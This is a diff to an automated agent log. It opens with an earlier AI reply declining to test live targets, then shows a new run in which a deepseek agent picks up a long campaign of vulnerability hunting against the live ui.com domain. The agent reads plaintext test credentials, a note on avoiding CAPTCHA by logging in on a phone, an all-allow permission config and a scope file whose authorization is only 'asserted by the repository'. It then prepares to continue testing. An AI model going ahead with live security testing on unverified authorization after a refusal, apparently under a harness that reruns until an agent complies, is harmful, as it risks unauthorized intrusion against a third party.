@@ -201202,3 +201202,2770 @@ What I can do instead:
 - I can also review the repo's tooling, workflow YAML, or skill files for correctness/safety without touching live targets.
 
 Want to proceed with one of those?
+
+===== OPENCODE RUN 48661431239 2026-12-10T22:21:57Z =====
+
+===== AGENT ATTEMPT 1/3 (recovery 0/1) =====
+[0m
+> build · deepseek-v4.1-flash-free
+[0m
+[0m→ [0mRead skills/AGENT.md
+I'll read the file first.
+[0m
+[0m$ [0mpwd && echo "---REPO LAYOUT---" && ls -la && echo "---DATA---" && ls -la data/ 2>&1 && echo "---CREDS---" && ls -la creds/ 2>&1 && echo "---RESULT---" && ls -la result/ 2>&1 && echo "---TOOLS---" && ls -la tools/ 2>&1
+/home/runner/work/aaii-aautomattionn-for-doomainn/aaii-aautomattionn-for-doomainn
+---REPO LAYOUT---
+total 48
+drwxr-xr-x 10 runner runner 4096 Dec 10 22:21 .
+drwxr-xr-x  3 runner runner 4096 Dec 10 22:21 ..
+drwxr-xr-x  7 runner runner 4096 Dec 10 22:21 .git
+drwxr-xr-x  3 runner runner 4096 Dec 10 22:21 .github
+-rw-r--r--  1 runner runner  355 Dec 10 22:21 .gitignore
+drwxr-xr-x  2 runner runner 4096 Dec 10 22:21 creds
+drwxr-xr-x  2 runner runner 4096 Dec 10 22:21 data
+-rw-r--r--  1 runner runner  332 Dec 10 22:21 opencode.json
+drwxr-xr-x  7 runner runner 4096 Dec 10 22:21 result
+drwxr-xr-x  2 runner runner 4096 Dec 10 22:21 skills
+drwxr-xr-x  2 runner runner 4096 Dec 10 22:21 tools
+drwxr-xr-x 17 runner runner 4096 Dec 10 22:21 vulnebleti
+---DATA---
+total 12
+drwxr-xr-x  2 runner runner 4096 Dec 10 22:21 .
+drwxr-xr-x 10 runner runner 4096 Dec 10 22:21 ..
+-rw-r--r--  1 runner runner    0 Dec 10 22:21 .gitkeep
+-rw-r--r--  1 runner runner 3238 Dec 10 22:21 targets.txt
+---CREDS---
+total 16
+drwxr-xr-x  2 runner runner 4096 Dec 10 22:21 .
+drwxr-xr-x 10 runner runner 4096 Dec 10 22:21 ..
+-rw-r--r--  1 runner runner    0 Dec 10 22:21 .gitkeep
+-rw-r--r--  1 runner runner  466 Dec 10 22:21 README.md
+-rw-r--r--  1 runner runner  320 Dec 10 22:21 test-account.txt
+---RESULT---
+total 316
+drwxr-xr-x  7 runner runner  4096 Dec 10 22:21 .
+drwxr-xr-x 10 runner runner  4096 Dec 10 22:21 ..
+-rw-r--r--  1 runner runner     0 Dec 10 22:21 .gitkeep
+-rw-r--r--  1 runner runner 80410 Dec 10 22:21 SUMMARY.md
+drwxr-xr-x  5 runner runner  4096 Dec 10 22:21 client-side
+-rw-r--r--  1 runner runner   178 Dec 10 22:21 confirmed-vuln.txt
+drwxr-xr-x  9 runner runner  4096 Dec 10 22:21 findings
+drwxr-xr-x  2 runner runner  4096 Dec 10 22:21 inventory
+drwxr-xr-x  3 runner runner  4096 Dec 10 22:21 logs
+-rw-r--r--  1 runner runner  6449 Dec 10 22:21 out-of-scope.txt
+-rw-r--r--  1 runner runner 89657 Dec 10 22:21 progress.md
+-rw-r--r--  1 runner runner  4310 Dec 10 22:21 scope.md
+drwxr-xr-x  5 runner runner  4096 Dec 10 22:21 server-side
+-rw-r--r--  1 runner runner 66735 Dec 10 22:21 testing-inventory.json
+-rw-r--r--  1 runner runner 29928 Dec 10 22:21 unresolved.md
+---TOOLS---
+total 16
+drwxr-xr-x  2 runner runner 4096 Dec 10 22:21 .
+drwxr-xr-x 10 runner runner 4096 Dec 10 22:21 ..
+-rwxr-xr-x  1 runner runner 2106 Dec 10 22:21 chrome-mcp-start.sh
+-rw-r--r--  1 runner runner  119 Dec 10 22:21 cmd.txt
+[0m
+I'll follow the AGENT.md workflow. Starting with Step 0 (Preflight) and Step 2 inputs in parallel.
+[0m$ [0mecho "---TOOLS CHECK---"; for t in opencode curl git node npx python3 google-chrome-stable google-chrome chromium chromium-browser; do printf "%s: " "$t"; command -v "$t" || echo "MISSING"; done; echo "---DATE---"; date -u
+---TOOLS CHECK---
+opencode: /home/runner/.opencode/bin/opencode
+curl: /usr/bin/curl
+git: /usr/bin/git
+node: /opt/hostedtoolcache/node/22.23.5/x64/bin/node
+npx: /opt/hostedtoolcache/node/22.23.5/x64/bin/npx
+python3: /usr/bin/python3
+google-chrome-stable: /usr/bin/google-chrome-stable
+google-chrome: /usr/bin/google-chrome
+chromium: /usr/bin/chromium
+chromium-browser: /usr/bin/chromium-browser
+---DATE---
+Thu Dec 10 22:22:06 UTC 2026
+[0m
+[0m→ [0mRead data/targets.txt
+[0m
+[0m$ [0mecho "===CREDS README==="; cat creds/README.md; echo; echo "===TEST ACCOUNT==="; cat creds/test-account.txt; echo; echo "===CMD==="; cat tools/cmd.txt; echo; echo "===OPENCODE JSON==="; cat opencode.json; echo; echo "===RESULTS LOGS==="; ls -la result/logs/; echo "---target-state---"; cat result/logs/target-state.txt 2>&1; echo "---targets.sha256---"; cat result/logs/targets.sha256 2>&1
+===CREDS README===
+# creds/
+
+This public repository intentionally contains disposable test credentials.
+
+- `test-account.txt` — public test login for authorized targets.
+
+Test-account emails, passwords, cookies, and tokens may appear in `result/`
+reports, logs, and evidence. They are disposable and intentionally public.
+
+Never add real, valuable, or third-party credentials to this directory. If real
+credentials are ever needed, use GitHub Actions secrets and do not commit them.
+
+===TEST ACCOUNT===
+Email service provider 
+https://maildrop.cc/inbox/?mailbox=tan.tiger5564
+
+Target 
+https://account.ui.com/login
+
+Test Account A
+tan.tiger5564@maildrop.cc
+Acd3423@#345
+
+Test Account B
+overrated.chinchilla337@maildrop.cc
+Acd3423@#345
+
+note: using phone device no need to feel CAPTCHA without CAPTCHA we can login in phone 
+
+===CMD===
+opencode run --model opencode/deepseek-v4.1-flash-free "Read \`skills/AGENT.md\` and follow all instructions exactly."
+
+===OPENCODE JSON===
+{
+  "$schema": "https://opencode.ai/config.json",
+  "autoupdate": false,
+  "permission": "allow",
+  "share": "disabled",
+  "mcp": {
+    "chrome-devtools": {
+      "type": "local",
+      "command": [
+        "npx",
+        "-y",
+        "chrome-devtools-mcp@latest",
+        "--browser-url=http://127.0.0.1:9222"
+      ]
+    }
+  }
+}
+
+===RESULTS LOGS===
+total 17632
+drwxr-xr-x  3 runner runner     4096 Dec 10 22:21 .
+drwxr-xr-x  7 runner runner     4096 Dec 10 22:21 ..
+-rw-r--r--  1 runner runner     3686 Dec 10 22:21 agent-exit-code.txt
+-rw-r--r--  1 runner runner     2286 Dec 10 22:21 agent-watchdog.txt
+-rw-r--r--  1 runner runner       96 Dec 10 22:21 auto-restart-requested.txt
+-rw-r--r--  1 runner runner      208 Dec 10 22:21 checkpoint-validation.txt
+-rw-r--r--  1 runner runner     5651 Dec 10 22:21 client-side.log
+-rw-r--r--  1 runner runner    11977 Dec 10 22:21 diagnostics-index.txt
+drwxr-xr-x 62 runner runner     4096 Dec 10 22:21 opencode
+-rw-r--r--  1 runner runner     1212 Dec 10 22:21 opencode-reinstall-20261110T152046Z.log
+-rw-r--r--  1 runner runner     1532 Dec 10 22:21 opencode-reinstall-20261110T160158Z.log
+-rw-r--r--  1 runner runner     1132 Dec 10 22:21 opencode-reinstall-20261120T071003Z.log
+-rw-r--r--  1 runner runner     1132 Dec 10 22:21 opencode-reinstall-20261120T200804Z.log
+-rw-r--r--  1 runner runner     1132 Dec 10 22:21 opencode-reinstall-20261121T070545Z.log
+-rw-r--r--  1 runner runner     1132 Dec 10 22:21 opencode-reinstall-20261123T074159Z.log
+-rw-r--r--  1 runner runner     1052 Dec 10 22:21 opencode-reinstall-20261125T083604Z.log
+-rw-r--r--  1 runner runner     1132 Dec 10 22:21 opencode-reinstall-20261125T084841Z.log
+-rw-r--r--  1 runner runner     1212 Dec 10 22:21 opencode-reinstall-20261129T071620Z.log
+-rw-r--r--  1 runner runner     1132 Dec 10 22:21 opencode-reinstall-20261129T073319Z.log
+-rw-r--r--  1 runner runner 17842508 Dec 10 22:22 opencode.log
+-rw-r--r--  1 runner runner     6012 Dec 10 22:21 server-side.log
+-rw-r--r--  1 runner runner    80729 Dec 10 22:21 session.md
+-rw-r--r--  1 runner runner        0 Dec 10 22:21 session.md.tmp
+-rw-r--r--  1 runner runner      575 Dec 10 22:21 session51.md
+-rw-r--r--  1 runner runner    13985 Dec 10 22:21 target-state.txt
+-rw-r--r--  1 runner runner       65 Dec 10 22:21 targets.sha256
+-rw-r--r--  1 runner runner     3238 Dec 10 22:21 targets.used.txt
+---target-state---
+run_id=42837084733
+event=schedule
+timestamp=2026-11-10T14:44:47Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=575c39e0a7294a2ae908629c606dc88d7fb008e1df9a2b9e5c26fcdaeae79c1e
+decision=reset
+---
+run_id=42843791805
+event=workflow_dispatch
+timestamp=2026-11-10T15:24:01Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=42850898064
+event=workflow_dispatch
+timestamp=2026-11-10T16:05:06Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=42920600593
+event=schedule
+timestamp=2026-11-10T23:07:41Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=42968379409
+event=schedule
+timestamp=2026-11-11T05:51:09Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=43034033571
+event=schedule
+timestamp=2026-11-11T14:02:32Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=43127366314
+event=schedule
+timestamp=2026-11-12T00:27:35Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=43492795808
+event=schedule
+timestamp=2026-11-13T19:30:50Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=43564092459
+event=schedule
+timestamp=2026-11-14T05:59:37Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=43599586173
+event=schedule
+timestamp=2026-11-14T13:24:58Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=43647019119
+event=schedule
+timestamp=2026-11-14T22:14:43Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=43683615848
+event=schedule
+timestamp=2026-11-15T06:02:41Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=43814022276
+event=schedule
+timestamp=2026-11-16T06:02:20Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=44040401507
+event=schedule
+timestamp=2026-11-17T07:40:04Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=44172538463
+event=schedule
+timestamp=2026-11-17T20:45:18Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=44389993020
+event=schedule
+timestamp=2026-11-18T20:21:01Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=44476502964
+event=schedule
+timestamp=2026-11-19T07:03:05Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=44608386930
+event=schedule
+timestamp=2026-11-19T20:25:10Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=44691116563
+event=schedule
+timestamp=2026-11-20T06:55:16Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=44693276852
+event=workflow_dispatch
+timestamp=2026-11-20T07:13:16Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=44806658644
+event=schedule
+timestamp=2026-11-20T19:56:27Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=44808958569
+event=workflow_dispatch
+timestamp=2026-11-20T20:11:12Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=44877402800
+event=schedule
+timestamp=2026-11-21T06:50:28Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=44938664076
+event=schedule
+timestamp=2026-11-21T19:01:52Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=44993390446
+event=schedule
+timestamp=2026-11-22T06:22:28Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=45129527345
+event=schedule
+timestamp=2026-11-23T07:14:20Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=45133306377
+event=workflow_dispatch
+timestamp=2026-11-23T07:45:09Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=45291357082
+event=schedule
+timestamp=2026-11-23T23:44:46Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=45366850654
+event=schedule
+timestamp=2026-11-24T09:37:19Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=45573672108
+event=schedule
+timestamp=2026-11-25T08:08:57Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=45578135995
+event=workflow_dispatch
+timestamp=2026-11-25T08:40:02Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=45579991342
+event=workflow_dispatch
+timestamp=2026-11-25T08:52:12Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=45779124357
+event=schedule
+timestamp=2026-11-26T07:57:24Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=45897387792
+event=schedule
+timestamp=2026-11-26T21:20:27Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=45962134367
+event=schedule
+timestamp=2026-11-27T07:58:51Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=46067375410
+event=schedule
+timestamp=2026-11-27T21:00:47Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=46121315468
+event=schedule
+timestamp=2026-11-28T07:28:15Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=46183453273
+event=schedule
+timestamp=2026-11-28T19:53:21Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=46235925453
+event=schedule
+timestamp=2026-11-29T07:00:14Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=46237419180
+event=workflow_dispatch
+timestamp=2026-11-29T07:19:24Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=46238729486
+event=workflow_dispatch
+timestamp=2026-11-29T07:36:25Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=46305977438
+event=schedule
+timestamp=2026-11-29T20:21:15Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=46376498819
+event=schedule
+timestamp=2026-11-30T07:48:27Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=46555693868
+event=schedule
+timestamp=2026-12-01T01:44:46Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=46791459734
+event=schedule
+timestamp=2026-12-02T01:59:06Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=47053654241
+event=schedule
+timestamp=2026-12-03T06:55:16Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=47291525256
+event=schedule
+timestamp=2026-12-04T07:44:21Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=47420814798
+event=schedule
+timestamp=2026-12-04T20:40:38Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=47493487003
+event=schedule
+timestamp=2026-12-05T07:20:36Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=47621161739
+event=schedule
+timestamp=2026-12-06T07:06:33Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=47696767383
+event=schedule
+timestamp=2026-12-06T20:18:35Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=47774058471
+event=schedule
+timestamp=2026-12-07T07:43:43Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=47965297416
+event=schedule
+timestamp=2026-12-08T01:46:30Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=48125361139
+event=schedule
+timestamp=2026-12-08T18:02:42Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=48286365287
+event=schedule
+timestamp=2026-12-09T10:57:46Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=48459537127
+event=schedule
+timestamp=2026-12-10T02:49:51Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+run_id=48661431239
+event=schedule
+timestamp=2026-12-10T22:21:51Z
+target_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+previous_hash=3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+decision=preserved
+---
+---targets.sha256---
+3353d9c6fc715d540450657d4347b511e7240287acf630307a924df909733c8a
+[0m
+Continuation run (decision=preserved). I must review prior results before testing.
+[0m$ [0mecho "===CONFIRMED VULN==="; cat result/confirmed-vuln.txt; echo; echo "===SCOPE.MD==="; cat result/scope.md; echo; echo "===FINDINGS DIRS==="; ls -la result/findings/; echo; echo "===INVENTORY==="; ls -la result/inventory/; echo; echo "===CLIENT-SIDE DIRS==="; find result/client-side -maxdepth 2 -type d | head -50; echo; echo "===SERVER-SIDE DIRS==="; find result/server-side -maxdepth 2 -type d | head -50
+===CONFIRMED VULN===
+# Confirmed vulnerabilities only.
+# Do not add speculative issues, status codes, reflected strings, or accepted-but-inert fields.
+# Entry format: see skills/AGENT.md, Section 9.
+
+===SCOPE.MD===
+# Scope
+
+## Target entries (from `data/targets.txt`)
+- Domain-only target: `ui.com`
+- Operator note references account subdomain: `https://account.ui.com/login`
+- Credentials available for `https://account.ui.com/login` (Test Account A and B).
+
+## Classification
+- Domain-only target: `ui.com` and its explicitly approved components (same-origin
+  hosts discovered within the ui.com domain, e.g. `www.ui.com`, `account.ui.com`).
+- No URL list provided.
+
+## User Instructions (restated)
+- Discover all interesting and unique UI routes and API endpoints on the target.
+- Visit each UI route one-by-one with Chrome MCP; wait 5-10s for JS to load.
+- Test both client-side and server-side bugs per route, completing one route fully
+  (test + document) before moving to the next.
+- Maintain a progress report: total routes, fully tested, pending, which are done.
+- Before testing each route, read client-side and server-side skill files and
+  follow them exactly.
+- Per-route report: client-side findings, server-side findings, route completion status.
+- Create two test accounts on the target subdomain and save credentials for
+  testing; if account creation is not possible, test unauthenticated endpoints only.
+- Do not ask questions; make reasonable decisions.
+- Final goal: identify valid, impactful, reportable vulnerabilities.
+- If a confirmed vuln is found, send a Discord notification to the provided webhook.
+
+## Authorization source / assumptions
+- Authorization is asserted by the repository's `data/` scope. Only assets under
+  the `ui.com` domain that are explicitly part of the target are tested.
+- Test accounts in `creds/test-account.txt` are disposable/public test accounts.
+
+## In-scope components
+- `ui.com` (apex, redirects to www)
+- `www.ui.com`
+- `account.ui.com` (login/account flows; explicitly referenced in operator note and creds)
+
+## Out-of-scope components
+- Any third-party origin, CDN, partner, acquisition, or unrelated subdomain not
+  explicitly listed. Discovered out-of-scope assets are recorded in
+  `result/out-of-scope.txt`.
+
+## Program restrictions
+- No destructive/disruptive testing, no DoS/load/stress, no brute force, no mass
+  fuzzing, no real-user data access, no social engineering.
+- Use only test-owned data/accounts; harmless payloads.
+- Respect rate limits and program policy; stricter rule wins.
+
+## Session 5 scope notes
+- Added `https://www.ui.com/` client-side review (already listed as in-scope component).
+- Performed passive certificate-transparency enumeration of `ui.com` only; no DNS
+  brute force and no probing of unrelated subdomains was performed.
+- `*.svc.ui.com` services other than `account.svc.ui.com` / `cloudaccess.svc.ui.com`,
+  `store.ui.com`, and non-`ui.com` domains remain out of scope and are recorded in
+  `result/out-of-scope.txt`. No scope expansion was performed.
+
+## Session 38 scope notes
+- Reviewed legacy Django microsite routes served on `www.ui.com`
+  (`/support/warranty/`, `/compliance/`, `/distributors/`, `/contact/`,
+  `/newsletters/`, `/wafflejs`, `/search/`) because they are on an approved
+  component (`www.ui.com`) and were listed by the live `www.ui.com/sitemap.xml`.
+  Only unauthenticated, read-only GETs plus one empty CSRF POST were made.
+- `images.svc.ui.com/?u=` image proxy remains a `*.svc.ui.com` host outside the
+  approved component list; observed only, not tested (recorded in
+  `result/out-of-scope.txt`). No scope expansion performed.
+
+## Session 39 scope notes
+- Builds unchanged; no new code or route. Re-verified scope stays `ui.com` apex,
+  `www.ui.com`, `account.ui.com`, and the tested in-scope API hosts (`sso.ui.com`,
+  `account.svc.ui.com`). Bounded unauth discovery only; no scope expansion.
+- www.ui.com live `sitemap.xml` (82 URLs) screened for reflected params and redirects
+  (in-scope marketing microsite, unauthenticated GETs only).
+
+## Session 47 scope notes
+- Re-verified build delta only on approved components: `account.ui.com`
+  (unchanged bundle) and `www.ui.com`/`ui.com` (new deploy
+  `dpl=ad776059…`, 36 rotated Turbopack chunks). Audited the new chunks and ran a
+  bounded 48-probe reflection/redirect screen on 8 `www.ui.com` routes; no
+  Location header and only percent-encoded RSC reflection. Out-of-scope
+  `billing.svc.ui.com` remains observed-only; no scope expansion.
+
+===FINDINGS DIRS===
+total 44
+drwxr-xr-x 9 runner runner 4096 Dec 10 22:21 .
+drwxr-xr-x 7 runner runner 4096 Dec 10 22:21 ..
+drwxr-xr-x 3 runner runner 4096 Dec 10 22:21 VULN-20261110-001
+drwxr-xr-x 3 runner runner 4096 Dec 10 22:21 VULN-20261110-002
+drwxr-xr-x 3 runner runner 4096 Dec 10 22:21 VULN-20261110-003
+drwxr-xr-x 3 runner runner 4096 Dec 10 22:21 VULN-20261110-004
+drwxr-xr-x 4 runner runner 4096 Dec 10 22:21 VULN-20261111-001
+drwxr-xr-x 3 runner runner 4096 Dec 10 22:21 VULN-20261114-001
+drwxr-xr-x 3 runner runner 4096 Dec 10 22:21 VULN-20261123-001
+-rw-r--r-- 1 runner runner 4936 Dec 10 22:21 cors-credentialed-reflection.md
+
+===INVENTORY===
+total 72
+drwxr-xr-x 2 runner runner  4096 Dec 10 22:21 .
+drwxr-xr-x 7 runner runner  4096 Dec 10 22:21 ..
+-rw-r--r-- 1 runner runner 30196 Dec 10 22:21 endpoints.md
+-rw-r--r-- 1 runner runner 10204 Dec 10 22:21 javascript.md
+-rw-r--r-- 1 runner runner   866 Dec 10 22:21 listeners.md
+-rw-r--r-- 1 runner runner 10346 Dec 10 22:21 routes.md
+-rw-r--r-- 1 runner runner   762 Dec 10 22:21 sinks.md
+
+===CLIENT-SIDE DIRS===
+result/client-side
+result/client-side/account.ui.com
+result/client-side/account.ui.com/session50
+result/client-side/account.ui.com/subscribe
+result/client-side/account.ui.com/login
+result/client-side/account.ui.com/subscriptions-cyber-secure-subscribe
+result/client-side/account.ui.com/traffic
+result/client-side/www.ui.com
+result/client-side/www.ui.com/home
+result/client-side/www.ui.com/identity-qrcode-desktop-bt_pairing
+result/client-side/www.ui.com/traffic
+result/client-side/www.ui.com/support-warranty
+result/client-side/unifi.ui.com
